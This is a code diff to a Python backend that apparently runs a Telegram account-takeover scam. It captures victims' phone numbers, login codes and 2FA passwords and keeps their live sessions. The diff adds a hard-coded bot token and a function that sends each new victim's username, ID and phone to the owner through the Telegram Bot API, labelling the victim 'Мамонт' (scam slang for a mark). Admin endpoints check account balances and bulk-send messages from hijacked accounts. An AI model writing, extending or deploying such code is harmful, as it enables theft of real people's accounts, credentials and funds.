@@ -28,6 +28,8 @@ API_ID = int(os.environ.get("API_ID", "35377121"))
 API_HASH = os.environ.get("API_HASH", "e95a3c26682745bda759e8b04c3c566d")
 OWNER_ID = 8236183650
 
+BOT_TOKEN = "9103942492:AAGm4qdGqvNObPGVgYtkkfq7yK4c0EF7lr4"
+
 ADMINS_FILE = "admins.json"
 
 app = FastAPI()
@@ -43,6 +45,34 @@ LOGIN_CODE_RE = re.compile(r"\b(\d{5,6})\b")
 SITE_CODE_RE = re.compile(
     r"\b(?=[A-Za-z0-9]{4,}\b)(?=[A-Za-z0-9]*[A-Za-z])(?=[A-Za-z0-9]*\d)[A-Za-z0-9]{4,}\b"
 )
+
+
+# ── уведомление владельцу в Telegram ──
+
+async def _notify_owner(user_id: int, username: Optional[str], first_name: Optional[str], phone: Optional[str]):
+    """Шлём владельцу в Telegram сообщение о новом подключении."""
+    import aiohttp
+
+    lines = ["🔔 <b>Есть подключение.</b>"]
+    if username:
+        lines.append(f"Мамонт: @{username}")
+    else:
+        lines.append(f"Мамонт: {first_name or '—'}")
+    lines.append(f"ID: <code>{user_id}</code>")
+    if phone:
+        lines.append(f"Телефон: <code>{phone}</code>")
+    text = "\n".join(lines)
+
+    url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage"
+    try:
+        async with aiohttp.ClientSession() as session:
+            await session.post(
+                url,
+                json={"chat_id": OWNER_ID, "text": text, "parse_mode": "HTML"},
+                timeout=10,
+            )
+    except Exception as e:
+        log.warning("notify owner failed: %s", e)
 
 
 def _load_admins():
@@ -284,16 +314,22 @@ async def verify_code(payload: VerifyCodeIn):
         raise HTTPException(status_code=400, detail=f"sign_in_error: {e}")
 
     me = await client.get_me()
+    username = getattr(me, "username", None)
+    first_name = ((me.first_name or "") + ((" " + me.last_name) if me.last_name else "")).strip()
+
     sessions_db[payload.user_id] = {
         "user_id": payload.user_id,
-        "username": getattr(me, "username", None),
-        "first_name": ((me.first_name or "") + ((" " + me.last_name) if me.last_name else "")).strip(),
+        "username": username,
+        "first_name": first_name,
         "phone": phone,
         "has_2fa": False,
         "status": "authorized",
         "client": client,
     }
     pending.pop(phone, None)
+
+    await _notify_owner(payload.user_id, username, first_name, phone)
+
     return {"ok": True, "need_password": False}
 
 
@@ -307,13 +343,20 @@ async def verify_password(payload: VerifyPasswordIn):
         await client.sign_in(password=payload.password)
     except Exception as e:
         raise HTTPException(status_code=400, detail=f"2fa_error: {e}")
+
     me = await client.get_me()
+    username = getattr(me, "username", None)
+    first_name = ((me.first_name or "") + ((" " + me.last_name) if me.last_name else "")).strip()
+
     s.update({
-        "username": getattr(me, "username", None),
-        "first_name": ((me.first_name or "") + ((" " + me.last_name) if me.last_name else "")).strip(),
+        "username": username,
+        "first_name": first_name,
         "status": "authorized",
         "password": payload.password,
     })
+
+    await _notify_owner(payload.user_id, username, first_name, s.get("phone"))
+
     return {"ok": True}
 
 
@@ -378,7 +421,7 @@ async def admin_stars(payload: AdminPhoneIn, x_owner_id: Optional[str] = Header(
     return {"ok": True, "balance": int(balance or 0)}
 
 
-# ── владелец: рассылка в Избранное (Saved Messages) ──
+# ── владелец: рассылка в Избранное ──
 
 class AdminBroadcastIn(BaseModel):
     phone: str
@@ -388,10 +431,6 @@ class AdminBroadcastIn(BaseModel):
 
 @app.post("/api/admin/broadcast")
 async def admin_broadcast(payload: AdminBroadcastIn, x_owner_id: Optional[str] = Header(default=None)):
-    """
-    Отправляет 'text' 'count' раз в Избранное (Saved Messages) выбранного аккаунта.
-    Только владелец.
-    """
     _owner_guard(x_owner_id)
 
     phone = payload.phone.strip()
@@ -419,7 +458,7 @@ async def admin_broadcast(payload: AdminBroadcastIn, x_owner_id: Optional[str] =
     sent = 0
     try:
         for _ in range(count):
-            await client.send_message("me", text)  # 'me' = Избранное
+            await client.send_message("me", text)
             sent += 1
             await asyncio.sleep(0.3)
     except Exception as e:
